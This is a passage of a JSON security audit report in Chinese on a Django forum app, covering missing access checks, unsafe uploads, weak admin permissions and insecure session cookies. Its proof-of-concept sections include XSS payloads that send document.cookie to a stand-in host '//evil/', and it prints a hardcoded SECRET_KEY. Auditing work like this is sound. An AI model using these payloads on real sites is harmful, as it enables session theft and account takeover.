+      "screenshot": "evidence/http_probe_ymedia_topics_dirlist.txt",
+      "screenshot_caption": "http_probe 文本证据：/ymedia/ydata/topics/ 目录索引页与 1.src 正文原文（工具集无浏览器截图能力，以探测器原文代替）",
+      "status": "verified"
+    },
+    "id": "F-012",
+    "dynamic_evidence": "",
+    "cvss_score": 8.5
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-284",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "None — 无需用户参与",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "High — 大量敏感数据泄露",
+      "I": "None — 不影响完整性",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N",
+    "severity": "high",
+    "summary": "目录/数据隔离缺失（ASVS V4.2.2）：ydata.models.Catalog.has_access(user) 是唯一的组级访问控制点（Catalog.groups 为空时所有人可访问，否则需在组），但它只在写路径被调用（wiki.add_post:141、ajax_add_topic:172、add_topic:192、replayAJAX:423）。所有读路径都不调用：wiki.topic:81-103、wiki.catalog:52-79、wiki.ajax_show_catalog:347-365、bbs.catalog:31-42、bbs.topic:44-56、bbs.catalog_forum:77-88。叠加 /ymedia/ydata/topics/ 目录可浏览（show_indexes=True），受限目录的正文实体直接可读。",
+    "source": "URL 中的 topic/catalog id 与 /ymedia/ydata/topics/<id>.src 静态路径",
+    "sink": "app/wiki/views.py:81 topic() 与 :51 catalog()、app/bbs/views.py:30,44（均无 has_access 调用）",
+    "preconditions": "需要存在至少一个绑定了 groups 的 Catalog（需运维在后台配置；代码层默认全空，若未配置则影响面为零）",
+    "impact": "被 Catalog.groups 限制为“仅组内用户可访问”的目录，其主题列表与正文依然可被任何匿名用户直接读取（改 id，或用 /ymedia/ydata/topics/ 目录索引），访问控制形同虚设。",
+    "remediation": "将所有读视图（wiki.topic/catalog/ajax_show_catalog/ajax_show_posts、bbs.views 全部）统一加上 `if not topic.catalog.has_access(request.user): return HttpResponseForbidden(...)`；将 has_access 封装为可复用装饰器/中间件；同时禁止目录列表与正文目录直读。",
+    "title": "目录级访问控制 has_access() 仅在写路径调用，阅读路径全部绕过受限目录隔离",
+    "evidence": [
+      {
+        "path": "app/wiki/views.py",
+        "line": 81,
+        "end_line": 93,
+        "quote": "@render_to('wiki/topic.html')\ndef topic(request, id):\n\n    try:\n        topic = Topic.objects.get(pk=id)\n    except Topic.DoesNotExist:\n        url = reverse ('wiki:topic_not_exist', args=[id])\n        return HttpResponseRedirect(url)\n\n    parents = get_parents (Catalog, topic.catalog.id)\n    edit_topic_perm = request.user.has_perm ('ydata.edit_topic')\n\n    posts = Post.objects.filter(topic=id, parent=None).order_by('created')"
+      },
+      {
+        "path": "app/wiki/views.py",
+        "line": 140,
+        "end_line": 142,
+        "quote": "    topic = get_object_or_404(Topic,pk=id)\n    if not topic.catalog.has_access(request.user):\n        return HttpResponseForbidden('<h1>您没有权限回复此帖！</h1>')"
+      },
+      {
+        "path": "app/ydata/models.py",
+        "line": 91,
+        "end_line": 101,
+        "quote": "    def has_access(self, user):\n        ''' 判断用户是否有权限，如果一个 Catalog 还未指定用户组，所有用户都有权限 '''\n        if self.groups.count() > 0:\n            if user.is_authenticated():\n                try:\n                    self.groups.get(user__pk=user.id)\n                except Group.DoesNotExist:\n                    return False\n            else:\n                return False\n        return True"
+      },
+      {
+        "path": "app/bbs/views.py",
+        "line": 44,
+        "end_line": 56,
+        "quote": "@render_to('bbs/topic.html')\ndef topic(request, id):\n\n    try:\n        topic = Topic.objects.get(pk=id)\n    except Topic.DoesNotExist:\n        url = reverse ('bbs:topic_not_exist', args=[id])\n        return HttpResponseRedirect(url)\n\n    parents = get_parents (Catalog, topic.catalog.id)\n    posts = Post.objects.filter(topic=topic)\n\n    return {'topic':topic, 'parents': parents, 'posts':posts}"
+      }
+    ],
+    "poc": "1) 代码对比：has_access() 只出现在写路径（app/wiki/views.py:141、:172、:192、:423），读路径 app/wiki/views.py:81-103 topic()、:51-79 catalog()、:346-365 ajax_show_catalog()、app/bbs/views.py:30 catalog()、:44 topic()、:76 catalog_forum() 均无 has_access 调用，也无需登录。\n2) 复现（假设 Catalog 1 已绑定 groups，仅组内用户可见）：\n```\nGET /wiki/catalog/1/ HTTP/1.1        → 200，列出该目录所有 Topic\nGET /wiki/topic/<id>/ HTTP/1.1       → 200，渲染受限主题与回复\nGET /bbs/topic/<id>/ HTTP/1.1        → 200，同样绕过\nGET /ymedia/ydata/topics/<id>.src    → 200，正文原文\n```\n3) 实测佐证：GET /ymedia/ydata/topics/ 返回 200 并列出全部 `1.src..20.src`；GET /ymedia/ydata/topics/1.src 返回 200 与主题正文原文（无需登录）。",
+    "verification": {
+      "artifact": "http_probe 证据：/ymedia/ydata/topics/ -> 200 目录索引；/ymedia/ydata/topics/1.src -> 200 正文原文",
+      "method": "代码审查（search has_access 定位调用点 + read_file 各读视图）+ http_probe 实测静态路径直读正文",
+      "observed": "search 确认 has_access 在全项目仅被写路径视图调用（wiki/views.py:141、172、192、423）；read_file 确认 wiki.topic/catalog/ajax_show_catalog 与 bbs.catalog/topic/catalog_forum 全部无 has_access 调用且无 @login_required。运行侧实测：GET /ymedia/ydata/topics/ → HTTP 200 `Index of ydata/topics/`（列出 1.src..20.html）；GET /ymedia/ydata/topics/1.src → HTTP 200，content-type: application/x-wais-source，响应体 `<script>document.title='TOPICXSS'</script>`（匿名可读主题正文原文）。未能在运行侧构造绑定 groups 的受限目录（仓库无 fixtures，且需写操作）。",
+      "screenshot": "evidence/http_probe_topics_index_bypass.txt",
+      "screenshot_caption": "http_probe 文本证据：匿名 GET /ymedia/ydata/topics/ 目录索引与 1.src 正文原文（工具集无浏览器截图能力）",
+      "status": "partially_verified"
+    },
+    "id": "F-013",
+    "dynamic_evidence": "",
+    "cvss_score": 8.5
+  },
+  {
+    "category": "file_handling",
+    "confidence": "high",
+    "cwe": "CWE-434",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "Low — 需要普通用户权限",
+      "UI": "Required — 需要受害者主动操作（如点击链接、访问页面）",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "Low — 有限信息泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "Low — 服务性能下降或部分中断"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:H/A:L",
+    "severity": "high",
+    "summary": "文件上传控制不足（ASVS V4.4.1）：(1) app/ydata/views.py:78 把用户文件名直接拼接为落盘名 `local_name = str(id) + '-' + str(req.user.id) + '-' + f.name`，未调 os.path.basename 或任何白名单，随后 :79-84 `save_path = os.path.join(MEDIA_ROOT, ATTACHMENT_UPLOAD_TO, local_name)` 并 `open(save_path,'wb+')`（若客户端保留路径分隔符则存在目录穿越面）；(2) 无任何文件类型/扩展名限制（只限制 512KB 大小）；(3) settings.py:74-75 MEDIA_ROOT 与 MEDIA_URL='/ymedia/' 同源，上传目录 /ymedia/ydata/attachments/ 直接以静态资源方式对外（实测可列目录），上传的 .html/.svg 可被浏览器直接解析为 HTML 执行；(4) app/ylab/views.py:24-34 的上传视图甚至无需登录（接受 req.FILES.values()[0] 并回显文件名）。",
+    "source": "multipart 上传的文件名（f.name）与文件内容",
+    "sink": "app/ydata/views.py:78-84 upload_single_file() 的 local_name 拼接与 open()；app/ylab/views.py:31-33 无认证上传与文件名注入 script",
+    "preconditions": "需一个登录账户（/ydata/uploadsf/<id>/）；/lab/uploadsf 无需登录",
+    "impact": "可在 /ymedia/ydata/attachments/ 下写入任意扩展名的文件（含 .html/.htm）并以同源 URL 对外，导致存储型 XSS 与钓鱼；文件名带路径分隔符时可能目录穿越写入任意可写路径（取决于 Django 1.2/1.3 是否已剥离上传文件名路径）；无认证的 /lab/uploadsf 可被匿名占满磁盘。",
+    "remediation": "上传文件名使用 uuid/secrets 生成并丢弃原始名（展示名单独入库并输出时转义）；用 os.path.basename + 白名单扩展名（并校验 content-type）；将上传目录移出静态服务路径（或禁止执行与目录列表），文件下载统一过带鉴权的视图；删除 /lab 上传视图。",
+    "title": "附件上传：文件名未消毒、无类型限制、上传目录与静态资源同源且可列目录（/lab/uploadsf 还无认证）",
+    "evidence": [
+      {
+        "path": "app/ydata/views.py",
+        "line": 77,
+        "end_line": 86,
+        "quote": "    else:\n        local_name = str(id) + '-' + str(req.user.id) + '-' + f.name\n        save_path = os.path.join(settings.MEDIA_ROOT,\n                                 ydata_settings.ATTACHMENT_UPLOAD_TO,\n                                 local_name)\n        save_file = open(save_path, 'wb+')\n        for chunk in f.chunks():\n            save_file.write(chunk)\n\n        attachment = Attachment(user=req.user, name=f.name, path=local_name, size=f.size, hash=fhash)"
+      },
+      {
+        "path": "app/ydata/views.py",
+        "line": 40,
+        "end_line": 44,
+        "quote": "    f = req.FILES['single_file'] #req.FILES.values()[0]\n    if f.size > ydata_settings.ATTACHMENT_SIZE_LIMIT:\n        notes = u'文件太大： %s (限制大小： %s)' % (f.size, ydata_settings.ATTACHMENT_SIZE_LIMIT)\n        r = u'<script type=\"text/javascript\">window.parent.UploadError(\"%s\");</script>' % notes\n        return HttpResponse(r)"
+      },
+      {
+        "path": "app/ylab/views.py",
+        "line": 24,
+        "end_line": 34,
+        "quote": "def upload_single_file(req):\n    ''' 仅仅处理上传的文件中的第一个 '''\n\n    if req.method != 'POST':\n        return HttpResponse(\"Just for POST test!\")\n\n    url = '/ydata/attachement/3'\n    attachment = req.FILES.values()[0]\n    innerHTML = u'<span><a href=\"%s\">%s</a>， %s， <a href=\"%s/delete\">删除</a></span>' % (url, attachment.name, attachment.size, url)\n    r = u'<script type=\"text/javascript\">window.parent.AfterSubmit(%s);</script>' % innerHTML\n    return HttpResponse(r)"
+      }
+    ],
+    "poc": "1) 实测：上传目录以静态路径对外且可列目录：\n```\nGET /ymedia/ydata/attachments/ HTTP/1.1\n```\n→ HTTP 200，页面 `<h1>Index of ydata/attachments/</h1>`，直接列出所有已上传文件及其文件名（含随机数）。\n2) 上传后可直接以同源 URL 访问：`/ymedia/ydata/attachments/<topicid>-<userid>-<原名>`。\n3) 假设已登录，上传 .html 文件以制造存储型 XSS：\n```\nPOST /ydata/uploadsf/1/ HTTP/1.1\nCookie: sessionid=<lowpriv>\nContent-Type: multipart/form-data; boundary=---X\n\n---X\\r\\nContent-Disposition: form-data; name=\"single_file\"; filename=\"pwn.html\"\\r\\nContent-Type: text/html\\r\\n\\r\\n<script>fetch('//evil/'+document.cookie)</script>\\r\\n---X--\n```\n→ 落盘路径 /ymedia/ydata/attachments/1-<uid>-pwn.html，向目标用户发送该 URL 即可在 ylinux.org 源下执行脚本。\n4) /lab/uploadsf 无需登录即可上传任意文件（见 F-010）。",
+    "verification": {
+      "artifact": "http_probe 证据日志：GET /ymedia/ydata/attachments/ -> 200 目录索引；GET /ymedia/ydata/topics/ -> 200 目录索引",
+      "method": "http_probe 只读 GET 实测（上传目录可列）+ 代码审查（ydata/views.py、ylab/views.py、settings.py 的 MEDIA_URL）",
+      "observed": "实测 GET /ymedia/ydata/attachments/ 返回 HTTP 200 且响应体为 `<h1>Index of ydata/attachments/</h1>` 列表（列出已上传文件名，证明上传目录以静态前缀对外且可枚举）；settings.py:74-75 确认 MEDIA_ROOT=PROJECT_ROOT+'/ymedia/' 与 MEDIA_URL='/ymedia/' 同源。代码侧确认 app/ydata/views.py:78 只做字符串拼接（无 basename/白名单），:41 仅校验大小，无扩展名/content-type 检查；app/ylab/views.py:24 无任何认证装饰器。因工具不允许 POST 上传，未实际执行上传。",
+      "screenshot": "evidence/http_probe_attachments_dirlist.txt",
+      "screenshot_caption": "http_probe 文本证据：/ymedia/ydata/attachments/ 目录索引（上传文件可直接枚举与访问）",
+      "status": "verified"
+    },
+    "id": "F-014",
+    "dynamic_evidence": "",
+    "cvss_score": 8.1
+  },
+  {
+    "category": "access_control",
+    "confidence": "high",
+    "cwe": "CWE-269",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "High — 需要管理员/特权账户",
+      "UI": "None — 无需用户参与",
+      "S": "Changed — 漏洞可影响其他组件（如沙箱逃逸）",
+      "C": "Low — 有限信息泄露",
+      "I": "High — 数据可被完全篡改",
+      "A": "High — 服务完全不可用"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:C/C:L/I:H/A:H",
+    "severity": "high",
+    "summary": "功能级授权粒度不足（ASVS V4.1.1）：最危险的运维接口全部以“内容域的目录删除权限” ydata.delete_catalog 为门槛，无独立的高危权限或 is_superuser 要求：app/admin/views.py:358 reboot（os.popen('whoami') → os.system('killall -u %s' % user) 杀进程）、:374 email_to_all（遍历 User.objects.all() 给全体用户发信）、:410 update_bbs（遍历所有 Catalog/Topic 回写 last_topic/last_post）、:431 push_news（推送邮件）。代码注释自认“先随便选个高级点的权限”（:357、:409）。同时 del_user:250 用不存在的权限名 'just_admin_can_delete' 依赖 has_perm 短路（仅 superuser 能过）。四者均不校验 request.method。",
+    "source": "认证会话（按 permission_required('ydata.delete_catalog') 判定）与 URL /admin/reboot/",
+    "sink": "app/admin/views.py:358-365 reboot() 的 os.system('killall -u %s' % user)",
+    "preconditions": "需持有 ydata.delete_catalog 权限的账户（普通内容运营角色即可）",
+    "impact": "持有一个普通目录删除权限的用户即可重启/杀进程导致服务中断、向全体用户群发邮件、全表数据重写，权限边界远超出其业务需求；叠加无 CSRF、无方法限制，纯 GET 即可完成。",
+    "remediation": "为 reboot/update_bbs/push_news/email_to_all 定义独立高危权限（如 ydata.system_maintenance）或直接要求 request.user.is_superuser；删除 os.system('killall -u %s' % user) 的写法，改由受控运维流程完成；所有运维端点改为 @require_POST + CSRF 保护并记审计日志。",
+    "title": "高危运维接口（reboot/群发邮件/全表刷新）仅用普通内容域权限 delete_catalog 保护，且 GET 可触发",
+    "evidence": [
+      {
+        "path": "app/admin/views.py",
+        "line": 357,
+        "end_line": 365,
+        "quote": "# 重启 fastcgi , 先随便选个高级点的权限\n@permission_required('ydata.delete_catalog')\ndef reboot(request):\n\n    import os\n    user=os.popen('whoami').read().strip()\n    os.system('killall -u %s' % user)\n\n    return HttpResponseRedirect(reverse('home:index'))"
+      },
+      {
+        "path": "app/admin/views.py",
+        "line": 374,
+        "end_line": 397,
+        "quote": "@permission_required('ydata.delete_catalog')\ndef email_to_all(request):\n    ''' 管理员群发邮件 '''\n\n\n    if request.method == 'POST':\n        form = ContactForm(request.POST)\n        if form.is_valid():\n            subject = form.cleaned_data['subject']\n            message = form.cleaned_data['message']\n            sender = form.cleaned_data['sender']\n\n            recipients = []"
+      },
+      {
+        "path": "app/admin/views.py",
+        "line": 409,
+        "end_line": 427,
+        "quote": "# 更新 Catalog 和 Topic 的部分信息 , 先随便选个高级点的权限\n@permission_required('ydata.delete_catalog')\ndef update_bbs(request):\n\n    # [DEBUG] Update the newest topic\n    for c in Catalog.objects.all():\n        t = Topic.objects.filter(catalog = c).order_by('-updated')\n        if t:\n            c.last_topic = t[0]\n            c.save()"
+      },
+      {
+        "path": "app/admin/views.py",
+        "line": 248,
+        "end_line": 257,
+        "quote": "# 这里用一个冒险的技巧，权限为'just_admin_can_delete'的\n# 就可以删除用户，但是这只有 superuser 可以验证为 True \n@permission_required('just_admin_can_delete')\n@render_to ('admin/del_user.html')\ndef del_user (request, id):\n\n    user = get_object_or_404 (User, pk=id)\n    # 这里等待以后验证是否已有其他关联\n    user.delete()\n    return HttpResponseRedirect(request.META.get('HTTP_REFERER', '/'))"
+      }
+    ],
+    "poc": "1) 权限门槛校验：app/admin/views.py:358、:374、:410、:431 四个视图全部标为 @permission_required('ydata.delete_catalog')，无任何 is_superuser / is_staff 判定，也无独立运维权限；代码注释自认“先随便选个高级点的权限”。\n2) 触发方式（纯 GET，无 CSRF token，无方法限制）：\n```\nGET /admin/reboot/ HTTP/1.1\nCookie: sessionid=<持有 ydata.delete_catalog 的账户会话>\n```\n代码路径：permission_required 通过 → os.popen('whoami').read().strip() → os.system('killall -u <osuser>') → 当前用户所有进程（含 FastCGI）被杀。\n3) 其他同门槛接口：GET /admin/update_bbs/（全表回写）、GET /admin/push_news/（群发）、POST /admin/user/email2all/（遍历 User.objects.all() 取齐邮箱后 loop send_mail）。\n4) 叠加 CSRF（见 F-011）：管理员只要浏览到恶意页面就能被触发 /admin/reboot/。",
+    "verification": {
+      "artifact": "代码证据：app/admin/views.py:357-365、:374、:409-427、:248-257；app/admin/urls.py:47-52",
+      "method": "代码审查（read_file 通读 app/admin/views.py 与 urls.py）",
+      "observed": "已确认 app/admin/views.py:358 与 :410 均有 @permission_required('ydata.delete_catalog')（非 is_superuser），reboot 中 :362-363 为 `os.popen('whoami').read().strip()` + `os.system('killall -u %s' % user)`；email_to_all:390-396 遍历 User.objects.all() 发信；update_bbs:414-426 全表回写；四处均无 request.method 校验。未实际请求 /admin/reboot/（会杀掉服务进程，属破坏性操作，被工具保护规则拦截）。",
+      "screenshot": "evidence/admin_reboot_permission_code.txt",
+      "screenshot_caption": "read_file 原文证据：reboot/email_to_all/update_bbs/push_news 均以 @permission_required('ydata.delete_catalog') 为门槛",
+      "status": "partially_verified"
+    },
+    "id": "F-015",
+    "dynamic_evidence": "",
+    "cvss_score": 8.9
+  },
+  {
+    "category": "misconfiguration",
+    "confidence": "high",
+    "cwe": "CWE-922",
+    "cvss_explanations": {
+      "AV": "Network — 攻击者可通过网络远程利用",
+      "AC": "Low — 无需特殊条件即可利用",
+      "PR": "None — 无需任何身份认证",
+      "UI": "Required — 需要受害者主动操作（如点击链接、访问页面）",
+      "S": "Unchanged — 漏洞只影响自身组件",
+      "C": "High — 大量敏感数据泄露",
+      "I": "Low — 数据可被部分修改",
+      "A": "None — 不影响可用性"
+    },
+    "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:L/A:N",
+    "severity": "high",
+    "summary": "会话令牌保护不足（ASVS V3.4.3 / V7.1.1）：app/sessions/middleware.py:37-41 的 response.set_cookie(...) 未传 httponly（Django 1.2 的 set_cookie 本身没有该参数），且 settings.py 全文未设置 SESSION_COOKIE_HTTPONLY / SESSION_COOKIE_SECURE（`secure=settings.SESSION_COOKIE_SECURE or None` 在未配置时传 None，即不带 Secure）。叠加已实测的反射型 XSS（F-001）与 markup='none' 无 safe_mode 的存储型 XSS，会话 ID 可被 document.cookie 直接读走。",
+    "source": "任意注入到页面的 JS（反射型 XSS 已实测，存储型 XSS 静态确认）",
+    "sink": "app/sessions/middleware.py:37-41 set_cookie() 缺 httponly 参数；settings.py 未配置 SESSION_COOKIE_HTTPONLY",
+    "preconditions": "需站点存在一处 XSS（本仓库多处确认）且受害者已登录",
+    "impact": "XSS 可直接读走会话 ID 并重放，实现无需口令的账户接管；缺失 Secure 标志则明文 HTTP 下会话 Cookie 也可被同网段嗅探。叠加会话完整性仅为 md5(pickle+硬编码 SECRET_KEY)（CWE-321），风险更高。",
+    "remediation": "升级 Django 并在 set_cookie 传 httponly=True（或直接改用 django.contrib.sessions 中间件）；显式设置 SESSION_COOKIE_HTTPONLY=True、SESSION_COOKIE_SECURE=True 并全站 HTTPS；登录后重新生成 session_key；将 SECRET_KEY 改为环境变量注入。",
+    "title": "会话 Cookie 未加 HttpOnly、也未配置 Secure，XSS 可直接窃取会话 ID 接管账户",
+    "evidence": [
+      {
+        "path": "app/sessions/middleware.py",
+        "line": 37,
+        "end_line": 41,
+        "quote": "                response.set_cookie(settings.SESSION_COOKIE_NAME,\n                        request.session.session_key, max_age=max_age,\n                        expires=expires, domain=settings.SESSION_COOKIE_DOMAIN,\n                        path=settings.SESSION_COOKIE_PATH,\n                        secure=settings.SESSION_COOKIE_SECURE or None)"
+      },
+      {
+        "path": "settings.py",
+        "line": 79,
+        "end_line": 79,
+        "quote": "SECRET_KEY = 'c#0cz^i$lyr6*b*xe-t@0tqc_c3dnju=+c1lk^k7(r^7lhz$g@'"
+      },
+      {
+        "path": "app/sessions/backends/base.py",
+        "line": 86,
+        "end_line": 90,
+        "quote": "    def encode(self, session_dict):\n        \"Returns the given session dictionary pickled and encoded as a string.\"\n        pickled = pickle.dumps(session_dict, pickle.HIGHEST_PROTOCOL)\n        pickled_md5 = md5_constructor(pickled + settings.SECRET_KEY).hexdigest()\n        return base64.encodestring(pickled + pickled_md5)"
+      }
+    ],
+    "poc": "1) 代码路径：登录后（app/account/views.py:33 login(request, user)）请求进入 SessionMiddleware.process_response → :37-41 set_cookie(..., secure=settings.SESSION_COOKIE_SECURE or None)，**无 httponly 参数** → 响应头形如：\n```\nSet-Cookie: sessionid=<40位hex>; Path=/; expires=...\n```\n无 HttpOnly、无 Secure。\n2) 叠合已实测的反射型 XSS（F-001）：\n```\nhttp://<target>/account/register/%3Cscript%3Efetch('//evil/'%2Bdocument.cookie)%3C/script%3E/\n```\n脚本在站点源下执行，能读到 sessionid 并外发（若带 HttpOnly 则 document.cookie 为空）。\n3) 攻击者拿到 sessionid 后直接带着该 cookie 访问即可冒充受害者（无需口令）。\n4) 静态搜索：settings.py 全文无 SESSION_COOKIE_HTTPONLY / SESSION_COOKIE_SECURE 配置项。",
+    "verification": {
+      "artifact": "代码证据：app/sessions/middleware.py:37-41；settings.py:79 与全文无 SESSION_COOKIE_HTTPONLY",
+      "method": "代码审查（read_file 通读 app/sessions/middleware.py）+ http_probe 检查登录响应头",
+      "observed": "read_file 确认 app/sessions/middleware.py:37-41 的 set_cookie 调用未传 httponly（Django 1.2 签名亦无此参），secure=settings.SESSION_COOKIE_SECURE or None 在 settings 未配置时为 None（无 Secure 标志）。http_probe 实测 GET /account/login/ 返回 HTTP 200、content-type: text/html，未观察到 Set-Cookie 头（该视图靠 set_test_cookie 在后续响应才写 Cookie）。未执行登录后比对响应头（工具不允许 POST 登录）。",
+      "status": "partially_verified"
+    },
+    "id": "F-016",
+    "dynamic_evidence": "",
+    "cvss_score": 7.1
+  }
+]
